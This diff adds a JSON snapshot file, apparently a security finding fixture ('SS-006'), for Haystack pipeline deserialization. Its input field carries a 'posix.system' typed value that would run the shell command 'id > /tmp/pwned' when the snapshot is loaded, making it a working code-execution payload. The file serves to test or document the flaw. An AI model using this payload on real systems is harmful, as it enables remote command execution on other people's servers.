@@ -1,0 +1,12 @@
+{
+  "pipeline": {"metadata": {}, "components": {}},
+  "pipeline_state": {
+    "inputs": {
+      "retriever": {
+        "query": {"type": "posix.system", "data": "id > /tmp/pwned"}
+      }
+    },
+    "pipeline_outputs": {}
+  },
+  "_comment": "SS-006: Haystack snapshot pipeline_state.inputs deserialized via _deserialize_value -> import_class_by_name('posix.system'). Reconstruction modeled on public Haystack source; not an exploit artifact."
+}
